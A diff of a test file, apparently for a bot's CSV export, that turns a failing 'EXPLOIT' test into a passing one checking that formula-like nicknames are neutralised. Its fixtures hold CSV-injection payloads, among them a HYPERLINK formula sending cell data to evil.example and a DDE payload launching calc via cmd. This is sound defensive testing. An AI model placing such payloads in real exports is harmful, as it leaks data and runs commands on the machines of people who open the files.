@@ -1152,9 +1152,9 @@ describe('permissions and information', () => {
     expect(reply.files).toEqual([]);
   });
 
-  // EXPLOIT (commands/export.ts csvEscape): a player sets a server nickname that starts with = + - or @. It ends up
-  // unescaped in the CSV an admin exports and opens in a spreadsheet, where it is evaluated as a formula.
-  it.failing('a nickname that is a spreadsheet formula is neutralised in the CSV export', async () => {
+  // A player sets a server nickname that starts with = + - or @. Unescaped in the CSV that an admin exports and opens
+  // in a spreadsheet it would be evaluated as a formula (commands/export.ts neutraliseFormula).
+  it('a nickname that is a spreadsheet formula is neutralised in the CSV export', async () => {
     world.player('alice', { nickname: '=HYPERLINK("http://evil.example/?"&A1,"click")' });
     world.player('bob', { nickname: "@SUM(1+1)*cmd|' /C calc'!A0" });
     world.player('carol', { nickname: '+1+1' });
